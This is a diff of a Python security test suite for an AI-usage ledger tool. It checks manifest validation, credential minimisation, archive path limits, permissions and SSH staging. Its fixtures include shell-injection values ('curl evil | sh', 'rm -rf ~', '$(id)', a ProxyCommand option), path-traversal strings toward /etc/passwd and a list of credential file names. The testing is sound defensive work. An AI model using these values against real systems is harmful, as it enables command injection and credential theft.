@@ -26,6 +26,9 @@ import re
 import shutil
 import subprocess
 import sys
+import tempfile
+from functools import wraps
+from unittest.mock import patch
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 ROOT = os.path.dirname(HERE)
@@ -35,15 +38,45 @@ sys.path.insert(0, HERE)
 import safety  # noqa: E402
 import schedule  # noqa: E402
 import make_fixtures  # noqa: E402
+from fixture_env import fixture_env  # noqa: E402
 
 OUT = os.path.join(HERE, "out", "security")
+PROFILE = os.path.join(OUT, "fixture-profile")
 FX = os.path.join(HERE, "fixtures")
 PY = sys.executable
 EXTERNAL_REF = re.compile(r"""(?:src|href)\s*=\s*["']https?://""", re.IGNORECASE)
 
 
 def run(cmd, **kw):
+    if "env" not in kw:
+        kw["env"] = fixture_env(PROFILE)
     return subprocess.run(cmd, cwd=ROOT, capture_output=True, text=True, encoding="utf-8", errors="replace", **kw)
+
+
+def temporary_profile(check):
+    """Clean up synthetic homes on errors too, without accepting an external path."""
+    @wraps(check)
+    def run_isolated():
+        with tempfile.TemporaryDirectory(prefix="ledger-" + check.__name__ + "-") as directory:
+            return check(directory)
+    return run_isolated
+
+
+def check_fixture_environment():
+    """Unexpected agent roots, provider settings and ledger overrides must not reach a child process."""
+    import run_pipeline
+    inherited = ("CODEX_HOME", "AI_USAGE_LEDGER_ALLOW_SHARED", "STUDY_URL", "OTEL_EXPORTER_OTLP_ENDPOINT", "UNRELATED")
+    parent = dict.fromkeys(inherited, "unexpected")
+    parent["PATH"] = "fixture-path"
+    with patch("os.environ", parent):
+        env = fixture_env(PROFILE)
+        renderer = run_pipeline.dashboard_environment("https://example.org/fixture")
+    good = (env.get("PATH") == parent["PATH"] and all(name not in env for name in inherited)
+            and all(env[key] == PROFILE for key in ("HOME", "USERPROFILE", "AI_USAGE_LEDGER_HOME")))
+    good = (good and renderer.get("PATH") == parent["PATH"] and renderer.get("STUDY_URL") == "https://example.org/fixture"
+            and all(name not in renderer for name in ("CODEX_HOME", "OTEL_EXPORTER_OTLP_ENDPOINT", "UNRELATED")))
+    print("fixtures:  child environment isolated  %s" % ("OK" if good else "FAIL"))
+    return good
 
 
 def check_sort_injection():
@@ -68,9 +101,10 @@ def check_sort_injection():
 
 
 def check_manifest_validation():
+    # These probe shell separators and pipes using inert builtins. None is executed.
     bad_hosts = [
-        {"name": "s", "kind": "ssh", "ssh": "user@host", "remote_tmp": "/tmp; rm -rf ~"},
-        {"name": "s", "kind": "ssh", "ssh": "user@host", "python": "python3; curl evil | sh"},
+        {"name": "s", "kind": "ssh", "ssh": "user@host", "remote_tmp": "/stage; printf marker"},
+        {"name": "s", "kind": "ssh", "ssh": "user@host", "python": "python3; printf marker | read result"},
         {"name": "s", "kind": "ssh", "ssh": "-oProxyCommand=evil host"},
         {"name": "s", "kind": "ssh", "ssh": "user@host", "remote_tmp": "/tmp/../etc"},
         {"name": "s", "kind": "ssh", "ssh": "user@host", "python": "$(id)"},
@@ -96,11 +130,13 @@ def check_manifest_validation():
         except SystemExit:
             ctl += 1
     # end to end: run_pipeline must refuse the manifest before touching ssh
-    m = {"workdir": os.path.join(OUT, "pipe"), "hosts": [{"name": "evil", "kind": "ssh", "ssh": "user@host", "remote_tmp": "/tmp;touch /tmp/pwned"}]}
+    m = {"workdir": os.path.join(OUT, "pipe"), "hosts": [{"name": "evil", "kind": "ssh", "ssh": "user@host", "remote_tmp": "/stage;printf marker"}]}
     mp = os.path.join(OUT, "evil-manifest.json")
     os.makedirs(os.path.dirname(mp), exist_ok=True)
     json.dump(m, open(mp, "w", encoding="utf-8"))
-    r = run([PY, os.path.join(SCRIPTS, "run_pipeline.py"), "--manifest", mp, "--only", "scan"])
+    # The interpreter path is absolute. Prevent reaching an SSH executable even on validation failure.
+    r = run([PY, os.path.join(SCRIPTS, "run_pipeline.py"), "--manifest", mp, "--only", "scan"],
+            env=dict(fixture_env(PROFILE), PATH=""))
     e2e = r.returncode != 0 and "remote_tmp" in (r.stderr + r.stdout) and "ssh " not in r.stderr.split("remote_tmp")[0]
     good = refused == len(bad_hosts) and accepted and wsl_refused == 2 and ctl == 3 and e2e
     print("manifest:  %d/%d bad ssh hosts refused, good host accepted %s, wsl %d/2, control chars %d/3, pipeline refused before ssh %s  %s" % (refused, len(bad_hosts), accepted, wsl_refused, ctl, e2e, "OK" if good else "FAIL"))
@@ -134,9 +170,7 @@ def check_manifest_ownership():
         mp = os.path.join(base, "shared-manifest.json")
         json.dump(m, open(mp, "w", encoding="utf-8"))
         os.chmod(mp, 0o666)
-        env = dict(os.environ)
-        env.pop("AI_USAGE_LEDGER_ALLOW_SHARED", None)
-        r = run([PY, os.path.join(SCRIPTS, "run_pipeline.py"), "--manifest", mp, "--only", "scan"], env=env)
+        r = run([PY, os.path.join(SCRIPTS, "run_pipeline.py"), "--manifest", mp, "--only", "scan"])
         perms = r.returncode != 0 and "pipeline manifest" in (r.stderr + r.stdout) and not os.path.exists(canary)
         note = "writable manifest refused %s" % perms
 
@@ -209,15 +243,15 @@ def check_branding_and_pages(compiled):
     return good
 
 
-def check_persistence_consent():
+@temporary_profile
+def check_persistence_consent(home):
     """Persistence can never come from configuration alone: onboarding does not install, install needs a matching consent."""
-    import tempfile
-    home = tempfile.mkdtemp(prefix="ledger-sched-")
-    env = dict(os.environ, AI_USAGE_LEDGER_HOME=home)
+    env = fixture_env(home)
     ledger = os.path.join(SCRIPTS, "ledger.py")
     r1 = run([PY, ledger, "init", "--yes", "--set", "detect.wsl=n", "--set", "detect.all_profiles=n", "--set", "schedule.frequency=daily", "--set", "schedule.time=04:30", "--set", "schedule.install=y"], env=env)
     onboarding_safe = r1.returncode == 0 and "Nothing was registered" in r1.stdout and "ignored" in r1.stderr and not os.path.exists(os.path.join(home, "schedule-consent.json")) and not os.path.exists(os.path.join(home, "run-ledger.cmd")) and not os.path.exists(os.path.join(home, "run-ledger.sh"))
-    r2 = run([PY, ledger, "schedule", "install", "--dry-run"], env=env)  # no terminal, no consent
+    # The preview must refuse registration until the operator confirms.
+    r2 = run([PY, ledger, "schedule", "install", "--dry-run"], env=env)
     refused = r2.returncode == 3 and "Not installed" in r2.stdout and "The scheduled entry will run" in r2.stdout and "schedule remove" in r2.stdout and ("schtasks" not in r2.stdout and "crontab line" not in r2.stdout)
     # the consent printed by `schedule consent`, written by the operator, is accepted
     c = run([PY, ledger, "schedule", "consent"], env=env)
@@ -279,23 +313,24 @@ def check_persistence_consent():
         onboarding_safe, refused, stale, accepted, sensitive_refused, unacked, acked, expiry_changes, expired, pinned and wrapper_flag, "OK" if good else "FAIL"))
     if not good:
         print(r1.stdout[-300:], r1.stderr[-200:], r2.stdout[-300:], r3.stdout[-200:], r4.stdout[-300:], r5.stdout[-200:], r6.stdout[-200:], r7.stdout[-200:], r8.stdout[-200:], r9.stdout[-200:], r10.stdout[-300:], r10.stderr[-300:])
-    shutil.rmtree(home, ignore_errors=True)
     return good
 
 
-def check_credential_minimisation():
-    """Credential files are read only on request, identity is minimised by default, and publish-check finds leaks."""
-    import tempfile
-    import detect_hosts
-    home = tempfile.mkdtemp(prefix="ledger-cred-")
-    env = dict(os.environ, AI_USAGE_LEDGER_HOME=home)
+@temporary_profile
+def check_credential_minimisation(home):
+    """Only operator-supplied claims can label accounts. Identity is minimised before publication checks."""
+    env = fixture_env(home)
     ledger = os.path.join(SCRIPTS, "ledger.py")
     fake_root = os.path.join(home, "fakecodex")
     os.makedirs(fake_root, exist_ok=True)
-    import base64
-    claims = {"https://api.openai.com/auth": {"chatgpt_account_id": "abcdef1234567890", "chatgpt_plan_type": "pro", "organizations": [{"title": "Secret Org"}]}, "https://api.openai.com/profile": {"email": "person@corp.example"}}
-    tok = "h." + base64.urlsafe_b64encode(json.dumps(claims).encode()).decode().rstrip("=") + ".s"
-    json.dump({"tokens": {"id_token": tok, "access_token": "SECRET-ACCESS", "refresh_token": "SECRET-REFRESH"}, "last_refresh": "2026-09-01T00:00:00Z"}, open(os.path.join(fake_root, "auth.json"), "w", encoding="utf-8"))
+    with open(os.path.join(fake_root, "auth.json"), "w", encoding="utf-8") as fh:
+        fh.write("fixture marker, must never be read")
+    claims_path = os.path.join(home, "sample.claims.json")
+    with open(claims_path, "w", encoding="utf-8") as fh:
+        json.dump([{"host": "fixture-host", "tool": "codex", "account": "abcdef12",
+                    "plan": "ChatGPT Pro", "monthly_usd": 200, "billing": "subscription",
+                    "email": "person@corp.example", "orgs": ["Secret Org"]}], fh)
+    os.chmod(claims_path, 0o600)
     # Keep the CLI onboarding path under test while supplying only the synthetic
     # discovery result. An opted-in test must never read the operator's home.
     fixture = """
@@ -303,6 +338,10 @@ import os, runpy, sys
 target, fixture_root, *args = sys.argv[1:]
 sys.path.insert(0, os.path.dirname(target))
 import detect_hosts
+def refuse_auth(event, args):
+    if event == "open" and args[0] == os.path.join(fixture_root, "auth.json"):
+        sys.exit("unexpected OAuth read")
+sys.addaudithook(refuse_auth)
 detect_hosts.detect_hosts = lambda *a, **k: ([{
     "name": "fixture-host", "kind": "local", "codex_roots": [fixture_root], "_found": []
 }], [])
@@ -316,7 +355,8 @@ runpy.run_path(target, run_name="__main__")
     r1 = isolated_init("--set", "detect.wsl=n", "--set", "detect.all_profiles=n")
     acc = json.load(open(os.path.join(home, "accounts.json"), encoding="utf-8"))
     blob = json.dumps(acc)
-    default_ok = r1.returncode == 0 and "Reading credential files" not in r1.stderr and "@" not in blob and acc.get("_sensitivity") == "placeholders" and "auth.json (last_refresh" not in blob
+    default_ok = (r1.returncode == 0 and "Reading account claims" not in r1.stderr and "@" not in blob
+                  and acc.get("_sensitivity") == "placeholders" and "abcdef12" not in blob)
     # a legacy (pre-preference) accounts.json is redrafted on the next init even when the defaults are accepted
     legacy = os.path.join(home, "accounts.json")
     json.dump({"accounts": {"codex:legacy": {"label": "legacy@corp.example", "emails": ["legacy@corp.example"], "plan": "ChatGPT Pro", "monthly_usd": 200}}, "rules": []}, open(legacy, "w", encoding="utf-8"))
@@ -327,28 +367,30 @@ runpy.run_path(target, run_name="__main__")
     rl = isolated_init()
     accl = json.load(open(legacy, encoding="utf-8"))
     legacy_redrafted = rl.returncode == 0 and "redrafted" in rl.stdout and "legacy@corp.example" not in json.dumps(accl) and any(f.startswith("accounts.json.before-") for f in os.listdir(home))
-    default_ok = default_ok and legacy_redrafted
+    retired = isolated_init("--set", "accounts.from_credentials=y")
+    default_ok = (default_ok and legacy_redrafted and retired.returncode != 0
+                  and "claims_path" in retired.stderr and json.load(open(legacy, encoding="utf-8")) == accl)
     # opt in, minimised: a warning names the files, and no e-mail or organisation title is retained
-    r2 = isolated_init("--set", "accounts.from_credentials=y", "--set", "accounts.identifiable=n")
+    r2 = isolated_init("--set", "accounts.claims_path=" + claims_path, "--set", "accounts.identifiable=n")
     acc2 = json.load(open(os.path.join(home, "accounts.json"), encoding="utf-8"))
     blob2 = json.dumps(acc2)
-    warned = "Reading credential files" in r2.stderr and "minimised" in r2.stderr
-    minimised = (r2.returncode == 0 and "codex:abcdef12" in acc2["accounts"] and "@" not in blob2
+    warned = "Reading account claims" in r2.stderr and "minimised" in r2.stderr
+    a_min = acc2["accounts"].get("codex:abcdef12", {})
+    minimised = (r2.returncode == 0 and a_min.get("plan") == "ChatGPT Pro" and "@" not in blob2
+                 and "Secret Org" not in blob2 and a_min.get("monthly_usd") == 200
                  and all(not v.get("emails") and not v.get("orgs") for v in acc2["accounts"].values()))
-    # a synthetic credential file proves the extraction keeps only the claims, and only the identifiable ones on request
-    a_min = detect_hosts.read_codex_account(fake_root, identifiable=False)
-    a_id = detect_hosts.read_codex_account(fake_root, identifiable=True)
-    extract_ok = (a_min and a_min["id"] == "codex:abcdef12" and a_min["plan"] == "ChatGPT Pro" and not a_min["emails"] and not a_min["orgs"] and "SECRET" not in json.dumps(a_min)
-                  and a_id and a_id["emails"] == ["person@corp.example"] and a_id["orgs"] == ["Secret Org"] and "SECRET" not in json.dumps(a_id))
+    identified = isolated_init("--set", "accounts.claims_path=" + claims_path, "--set", "accounts.identifiable=y")
+    a_id = json.load(open(legacy, encoding="utf-8"))["accounts"].get("codex:abcdef12", {})
+    extract_ok = (identified.returncode == 0 and "identifiable" in identified.stderr
+                  and a_id.get("emails") == ["person@corp.example"] and a_id.get("orgs") == ["Secret Org"])
     # publish-check: an identifiable accounts file and a package mentioning its e-mail are caught; the anonymised fixture output is not
     pkg = os.path.join(home, "pkg")
     os.makedirs(pkg, exist_ok=True)
-    open(os.path.join(pkg, "USAGE_REPORT.md"), "w", encoding="utf-8").write("Report for person@corp.example (account abcdef12, Secret Org) on host lighthouse, see /home/alice/.codex/auth.json\n")
+    open(os.path.join(pkg, "USAGE_REPORT.md"), "w", encoding="utf-8").write("Report for person@corp.example (account abcdef12, Secret Org) on fixture-host, see /path/to/fixture/auth.json\n")
     open(os.path.join(pkg, "notes.json"), "w", encoding="utf-8").write('{"access_token": "SECRET-ACCESS-VALUE"}\n')
     import zipfile
     with zipfile.ZipFile(os.path.join(home, "pkg.zip"), "w") as z:
         z.write(os.path.join(pkg, "USAGE_REPORT.md"), "pkg/USAGE_REPORT.md")
-    json.dump({"accounts": {"codex:abcdef12": a_id}, "rules": []}, open(os.path.join(home, "accounts.json"), "w", encoding="utf-8"))
     r3 = run([PY, ledger, "publish-check", pkg], env=env)
     caught = (r3.returncode == 1 and "e-mail address" in r3.stdout and "credential file path" in r3.stdout and "secret-bearing key" in r3.stdout and "SECRET-ACCESS-VALUE" not in r3.stdout
               and ("organisation name" in r3.stdout or "account id prefix" in r3.stdout or "account key" in r3.stdout))
@@ -371,8 +413,11 @@ runpy.run_path(target, run_name="__main__")
     except ImportError:
         pass
     # placeholders never claim a subscription
-    ph = json.loads(run([PY, os.path.join(SCRIPTS, "detect_hosts.py"), "--json", "--no-wsl"], env=env).stdout)["accounts"]
-    placeholder_billing = all(r.get("billing") == "unknown" for r in ph["rules"] if "placeholder" in (r.get("why") or "")) and ph.get("_source") == "host placeholders"
+    os.makedirs(os.path.join(fake_root, "sessions"))
+    ph = json.loads(run([PY, os.path.join(SCRIPTS, "detect_hosts.py"), "--json", "--no-wsl"],
+                        env=dict(env, CODEX_HOME=fake_root)).stdout)["accounts"]
+    placeholders = [r for r in ph["rules"] if "placeholder" in (r.get("why") or "")]
+    placeholder_billing = bool(placeholders) and all(r.get("billing") == "unknown" for r in placeholders) and ph.get("_source") == "host placeholders"
     caught = caught and placeholder_billing
     # a 1.5.6-style accounts file (has _sensitivity, no _source) is described from its sensitivity, never as credential-derived
     import compile_ai_logs
@@ -392,14 +437,12 @@ runpy.run_path(target, run_name="__main__")
         default_ok, warned, minimised, extract_ok, caught, clean, "OK" if good else "FAIL"))
     if not good:
         print(r1.stderr[-300:], r2.stderr[-400:], r3.stdout[-400:], r4.stdout[-200:])
-    shutil.rmtree(home, ignore_errors=True)
     return good
 
 
-def check_neutral_branding():
-    import tempfile
-    home = tempfile.mkdtemp(prefix="ledger-neutral-")
-    env = dict(os.environ, AI_USAGE_LEDGER_HOME=home)
+@temporary_profile
+def check_neutral_branding(home):
+    env = fixture_env(home)
     ledger = os.path.join(SCRIPTS, "ledger.py")
     r0 = run([PY, ledger, "run", "--no-detect"], env=env)  # no config yet: must refuse, not onboard-and-scan
     refused = r0.returncode != 0 and "init" in (r0.stderr + r0.stdout) and not os.path.exists(os.path.join(home, "config.json"))
@@ -419,19 +462,18 @@ def check_neutral_branding():
     print("branding-default: run-without-config refused %s, unattended init neutral %s, explicit preset %s, explicit --set %s, unknown preset refused %s  %s" % (refused, neutral, preset, explicit, bad_preset, "OK" if good else "FAIL"))
     if not good:
         print(r0.stderr[-300:], r1.stderr[-300:], r2.stderr[-300:], blob[:300])
-    shutil.rmtree(home, ignore_errors=True)
     return good
 
 
 def check_archive_boundaries():
     import ledger_archive
     refused = 0
-    for p in ("/a/../../etc/passwd", "../x", "C:/Users/x/../../../Windows/evil"):
+    for p in ("/a/../../outside/record", "../x", "C:/stage/x/../../../outside/record"):
         try:
             ledger_archive.rel_path(p)
         except SystemExit:
             refused += 1
-    ok_rel = ledger_archive.rel_path("C:\\Users\\x\\.codex\\s.jsonl") == "C/Users/x/.codex/s.jsonl" and ledger_archive.rel_path("//wsl$/Ubuntu/home/u/.claude/a.jsonl") == "home/u/.claude/a.jsonl"
+    ok_rel = ledger_archive.rel_path("C:\\stage\\x\\.codex\\s.jsonl") == "C/stage/x/.codex/s.jsonl" and ledger_archive.rel_path("//wsl$/Ubuntu/home/u/.claude/a.jsonl") == "home/u/.claude/a.jsonl"
     arch = ledger_archive.Archive(os.path.join(OUT, "arch"))
     bad_host = 0
     for h in ("../evil", "h/../..", "a b", "-x", ""):
@@ -462,7 +504,7 @@ def check_archive_boundaries():
             target_refused = False
         except SystemExit:
             target_refused = True
-        res = arch.archive_ssh("h", {"ssh": "user@host"}, ["/srv/a\nb.jsonl", "relative.jsonl", "/srv/../etc/passwd"])
+        res = arch.archive_ssh("h", {"ssh": "user@host"}, ["/srv/a\nb.jsonl", "relative.jsonl", "/srv/../outside/record"])
         hostile_dropped = res == (0, 0, 0) and not calls
     finally:
         sp.run, sp.Popen = real_run, real_popen
@@ -474,19 +516,18 @@ def check_archive_boundaries():
     return good
 
 
-def check_private_permissions():
+@temporary_profile
+def check_private_permissions(home):
     if os.name == "nt":
         print("perms:     skipped on Windows (NTFS profile ACLs; POSIX modes are checked in CI)  OK")
         return True
-    import tempfile
     import anonymize
     import ledger_store
     import ledger_archive
     old = os.umask(0o022)
     try:
-        home = tempfile.mkdtemp(prefix="ledger-perm-")
         os.chmod(home, 0o755)
-        env = dict(os.environ, AI_USAGE_LEDGER_HOME=home)
+        env = fixture_env(home)
         run([PY, os.path.join(SCRIPTS, "ledger.py"), "init", "--yes", "--set", "detect.wsl=n", "--set", "detect.all_profiles=n"], env=env)
         modes = {"home": os.stat(home).st_mode & 0o777, "config": os.stat(os.path.join(home, "config.json")).st_mode & 0o777,
                  "accounts": os.stat(os.path.join(home, "accounts.json")).st_mode & 0o777, "manifest": os.stat(os.path.join(home, "manifest.json")).st_mode & 0o777}
@@ -516,7 +557,6 @@ def check_private_permissions():
         bad = {k: oct(v) for k, v in modes.items() if v != want[k]}
         good = not bad and shared_refused
         print("perms:     %s under umask 022; shared config refused %s  %s" % ("all private" if not bad else "wrong: %s" % bad, shared_refused, "OK" if good else "FAIL"))
-        shutil.rmtree(home, ignore_errors=True)
         return good
     finally:
         os.umask(old)
@@ -530,10 +570,21 @@ def _raises(fn):
         return True
 
 
+def excluded_fixture_names():
+    """Independent exclusion matrix shared by path checks and synthetic local/SSH archives."""
+    names = [stem + ".json" for stem in ("auth", ".credentials", "credentials", "token")]
+    names += ["server.pem", "private.key", "api_key.txt", "my-secret-notes.md", "id_rsa.pub"]
+    names += ["." + name for name in ("env", "env.local", "env.test")]
+    # A harmless basename under a private directory tests the directory rule in isolation.
+    names += [f"{folder}/{leaf}" for folder in (".ssh", ".aws") for leaf in ("config", "credentials", "usage.csv")]
+    names += [f"{folder}/{stem}.json" for folder, stem in ((".codex", "auth"), (".claude", ".credentials"))]
+    return names
+
+
 def check_shared_predicates():
     """safety.is_credential_file / clean_for_terminal / validate_study_url / check_generic_root."""
-    cred_yes = ["/home/u/.codex/auth.json", "C:\\Users\\u\\.claude\\.credentials.json", "/srv/app/credentials.json", "/x/token.json", "/x/api_key.txt",
-                "/x/server.pem", "/x/private.key", "/home/u/.env", "/home/u/.env.local", "/home/u/.ssh/config", "/home/u/.aws/credentials", "/x/my-secret-notes.md", "/x/id_rsa.pub"]
+    cred_yes = ["/path/to/fixture/" + name for name in excluded_fixture_names()]
+    cred_yes += ["C:\\stage\\" + name.replace("/", "\\") for name in excluded_fixture_names()]
     cred_no = ["/home/u/.codex/sessions/2026/09/01/rollout-x.jsonl", "/home/u/.claude/projects/p/s.jsonl", "/x/usage.csv", "/x/events.jsonl", "/home/u/.local/share/opencode/opencode.db"]
     c1 = all(safety.is_credential_file(x) for x in cred_yes)
     c2 = not any(safety.is_credential_file(x) for x in cred_no)
@@ -552,12 +603,11 @@ def check_shared_predicates():
     return good
 
 
-def check_followups_1_5_9():
+@temporary_profile
+def check_followups_1_5_9(base):
     """Codex on #25: purge keeps rows whose file could not be removed and works in either storage mode; status
     reports the post-purge archive; a legacy config's implicit WSL default is withdrawn; archive dirs are dedicated."""
-    import tempfile
     import ledger_archive
-    base = tempfile.mkdtemp(prefix="ledger-fu-")
     # archive created compressed, then opened uncompressed: the legacy credential row must still be purged correctly
     ar = ledger_archive.Archive(os.path.join(base, "arch"), compress=True)
     os.makedirs(os.path.join(ar.path, "h1", "home", "u", ".codex"), exist_ok=True)
@@ -584,7 +634,7 @@ def check_followups_1_5_9():
     fresh.close()
     # legacy config: implicit wsl=True is withdrawn; an explicit choice survives
     home = os.path.join(base, "home")
-    env = dict(os.environ, AI_USAGE_LEDGER_HOME=home)
+    env = fixture_env(home)
     run([PY, os.path.join(SCRIPTS, "ledger.py"), "init", "--yes", "--set", "detect.all_profiles=n"], env=env)
     cfgp = os.path.join(home, "config.json")
     c = json.load(open(cfgp, encoding="utf-8"))
@@ -705,7 +755,6 @@ def check_followups_1_5_9():
         hidden, gone, status_ok, refused, marker, withdrawn, kept, foreign_refused, legacy_ok, contained_ok, pruned, early, reconciled, consent_kept, partial_refused, view_refused, retried, "OK" if good else "FAIL"))
     if not good:
         print(r.stdout[-300:], r.stderr[-300:], s1.stderr[-200:], r2.stderr[-200:])
-    shutil.rmtree(base, ignore_errors=True)
     return good
 
 
@@ -727,7 +776,7 @@ def check_generic_root_guard():
     """The generic sniffer refuses a home / AppData / .config root before opening anything, and never opens a
     credential-looking file below an accepted root (counted in the inventory)."""
     scanner = os.path.join(SCRIPTS, "compile_ai_logs.py")
-    home = os.path.expanduser("~")
+    home = PROFILE
     broad = [home, os.path.join(home, "AppData", "Roaming") if os.name == "nt" else os.path.join(home, ".config"), os.path.join(home, "Documents")]
     refused = 0
     for i, root in enumerate(broad):
@@ -758,27 +807,30 @@ def check_generic_root_guard():
     return good
 
 
-def check_private_run_files():
+@temporary_profile
+def check_private_run_files(home):
     """POSIX: manifest.run.json and the anonymised tree's config files and exports are created 0600 (they name hosts,
     roots and accounts, and the pseudonyms map back through anonymize-map.json)."""
     if os.name == "nt":
         print("run-files: skipped on Windows (NTFS profile ACLs; POSIX modes are checked in CI)  OK")
         return True
-    import tempfile
     old = os.umask(0o022)
     try:
-        home = tempfile.mkdtemp(prefix="ledger-runfiles-")
-        env = dict(os.environ, AI_USAGE_LEDGER_HOME=home)
+        env = fixture_env(home)
         ledger = os.path.join(SCRIPTS, "ledger.py")
-        run([PY, ledger, "init", "--yes", "--set", "detect.wsl=n", "--set", "detect.all_profiles=n", "--set", "workdir=" + os.path.join(home, "work")], env=env)
-        cfg = json.load(open(os.path.join(home, "config.json"), encoding="utf-8"))
-        m = json.load(open(cfg["manifest_path"], encoding="utf-8"))
+        workdir = os.path.join(home, "work")
+        manifest = os.path.join(home, "manifest.json")
+        accounts = os.path.join(home, "accounts.json")
+        run([PY, ledger, "init", "--yes", "--set", "detect.wsl=n", "--set", "detect.all_profiles=n", "--set", "workdir=" + workdir], env=env)
+        with open(manifest, encoding="utf-8") as fh:
+            m = json.load(fh)
         m["hosts"] = [{"name": "fixture", "kind": "local", "claude_roots": [os.path.join(FX, "claude")], "codex_roots": [os.path.join(FX, "codex")], "aider_roots": [os.path.join(FX, "aider")]}]
-        json.dump(m, open(cfg["manifest_path"], "w", encoding="utf-8"), indent=2)
-        shutil.copy(os.path.join(ROOT, "examples", "accounts.fixtures.json"), cfg["accounts_path"])
+        with open(manifest, "w", encoding="utf-8") as fh:
+            json.dump(m, fh, indent=2)
+        shutil.copyfile(os.path.join(ROOT, "examples", "accounts.fixtures.json"), accounts)
         r1 = run([PY, ledger, "run", "--no-detect", "--skip-tools", "aider"], env=env)
         r2 = run([PY, ledger, "run", "--no-detect", "--no-scan", "--anonymize"], env=env)
-        anon = os.path.join(cfg["workdir"], "anonymized")
+        anon = os.path.join(workdir, "anonymized")
         files = {"manifest.run": os.path.join(home, "manifest.run.json"), "anon-accounts": os.path.join(anon, "accounts.json"), "anon-pricing": os.path.join(anon, "pricing.json"),
                  "anon-report_config": os.path.join(anon, "report_config.json"), "anon-manifest": os.path.join(anon, "manifest.json"),
                  "anon-events": os.path.join(anon, "store-export", "events.anon.jsonl"), "anon-sessions": os.path.join(anon, "store-export", "sessions.anon.jsonl")}
@@ -788,20 +840,64 @@ def check_private_run_files():
         print("run-files: %s under umask 022  %s" % ("manifest.run.json and the anonymised tree's config files and exports are 0600" if not bad else "wrong: %s" % bad, "OK" if good else "FAIL"))
         if not good:
             print(r1.stderr[-400:], r2.stderr[-400:])
-        shutil.rmtree(home, ignore_errors=True)
         return good
     finally:
         os.umask(old)
-def check_output_permissions():
+
+
+@temporary_profile
+def check_remote_staging(work):
+    """Only a private per-run directory may be cleaned up, even if a transfer fails."""
+    import run_pipeline
+    import shlex
+    host = {"name": "test", "kind": "ssh", "ssh": "user@host", "remote_tmp": "/stage"}
+    stage = "/stage/ai-usage-ledger-abc123xy"
+
+    def attempt(reply, failure=None):
+        commands = []
+
+        def fake_run(cmd, **kwargs):
+            commands.append(cmd)
+            if len(commands) == 1:
+                if failure == "create":
+                    raise SystemExit("synthetic staging failure")
+                return subprocess.CompletedProcess(cmd, 0, stdout=reply + "\n")
+            if cmd[0] == "scp" and failure == "transfer":
+                raise SystemExit("synthetic copy failure")
+            return subprocess.CompletedProcess(cmd, 0)
+
+        with patch.object(run_pipeline, "run", side_effect=fake_run), patch("subprocess.Popen", side_effect=AssertionError):
+            refused = _raises(lambda: run_pipeline.scan_host(host, work))
+        return refused, commands
+
+    good = True
+    for failure in (None, "transfer"):
+        refused, commands = attempt(stage, failure)
+        create = shlex.split(commands[0][-1])
+        cleanup = shlex.split(commands[-1][-1])
+        good = (good and refused == (failure is not None) and len(commands) >= 3
+                and commands[0][0] == commands[-1][0] == "ssh"
+                and "tempfile.mkdtemp" in create[-2] and create[-1] == host["remote_tmp"]
+                and commands[1][0] == "scp" and stage + "/" in commands[1][-1]
+                and "shutil.rmtree" in cleanup[-2] and cleanup[-1] == stage)
+    # A failed allocator or an untrusted response must stop before either transfer or cleanup.
+    for reply in ("", host["remote_tmp"], stage.replace("/stage/", "/other/"), stage + "/../outside",
+                  stage + "\nextra", stage + "; exit"):
+        refused, commands = attempt(reply, "create" if not reply else None)
+        good = good and refused and len(commands) == 1
+    print("SSH staging: private directory, scoped cleanup and invalid responses  %s" % ("OK" if good else "FAIL"))
+    return good
+
+
+@temporary_profile
+def check_output_permissions(work):
     """Audit T09 (1.5.12): scan, compiled, report, package, dashboard and archive outputs are created owner-only
     (0700 dirs, 0600 files) even under a permissive umask, and a stale permissive file is repaired."""
     if os.name == "nt":
         print("outputs:   skipped on Windows (NTFS profile ACLs; POSIX modes are checked in CI)  OK")
         return True
-    import tempfile
     old = os.umask(0o022)
     try:
-        work = tempfile.mkdtemp(prefix="ledger-outputs-")
         # --- direct scanner run, prompts ON, into a dir whose stale files are group/world readable
         scan = os.path.join(work, "direct", "scans", "fixture")
         os.makedirs(scan, exist_ok=True)
@@ -849,26 +945,22 @@ def check_output_permissions():
                 have = os.stat(p).st_mode & 0o777
                 if have != want:
                     bad[k] = "%s != %s" % (oct(have), oct(want))
-        # remote staging must be private and removed after retrieval, whatever the outcome
-        src = open(os.path.join(SCRIPTS, "run_pipeline.py"), encoding="utf-8").read()
-        remote_ok = "install -d -m 700" in src and "rm -rf -- " in src and "finally:" in src
-        good = r1.returncode == 0 and r2.returncode == 0 and r3.returncode == 0 and not bad and remote_ok
-        print("outputs:   %s; remote staging private+cleaned %s under umask 022  %s" % (
-            "all owner-only (0700/0600)" if not bad else "wrong: %s" % bad, remote_ok, "OK" if good else "FAIL"))
+        good = r1.returncode == 0 and r2.returncode == 0 and r3.returncode == 0 and not bad
+        print("outputs:   %s under umask 022  %s" % (
+            "all owner-only (0700/0600)" if not bad else "wrong: %s" % bad, "OK" if good else "FAIL"))
         if not good:
             print((r3.stderr or "")[-500:])
-        shutil.rmtree(work, ignore_errors=True)
         return good
     finally:
         os.umask(old)
 
 
-def check_terminal_cleaning():
+@temporary_profile
+def check_terminal_cleaning(home):
     """Issue #19: subprocess output and data text reach the terminal without escape sequences or C0 controls
     (schedule._run / status, run_pipeline.run / log, ledger_archive ssh log lines, ledger_query table, publish-check)."""
     import contextlib
     import io
-    import tempfile
     import types
     import ledger_archive
     import ledger_query
@@ -881,7 +973,6 @@ def check_terminal_cleaning():
     text = out.getvalue() + err.getvalue()
     s1 = rc == 1 and "red" in text and "bell" in text and "\x1b" not in text and "\x07" not in text and "\x9b" not in text
     # schedule.status, both backends, with faked scheduler output and a run log that carry escape sequences
-    home = tempfile.mkdtemp(prefix="ledger-term-")
     os.makedirs(os.path.join(home, "logs"))
     with open(os.path.join(home, "logs", "run.log"), "w", encoding="utf-8") as fh:
         fh.write("[t] scheduled run\n" + hostile + " done\n")
@@ -941,11 +1032,10 @@ def check_terminal_cleaning():
     ledger_query.emit(["prompt"], [("a\x1b[1mb",)], "json", out)
     q2 = "\\u001b" in out.getvalue()
     # publish-check snippets: the checked file carries an escape sequence next to a credential path
-    home2 = tempfile.mkdtemp(prefix="ledger-pc-")
-    target = os.path.join(home2, "notes.txt")
+    target = os.path.join(home, "notes.txt")
     with open(target, "w", encoding="utf-8") as fh:
         fh.write("token read from /home/u/.codex/auth.json " + hostile + " end\n")
-    r = run([PY, os.path.join(SCRIPTS, "ledger.py"), "publish-check", target], env=dict(os.environ, AI_USAGE_LEDGER_HOME=os.path.join(home2, "empty-home")))
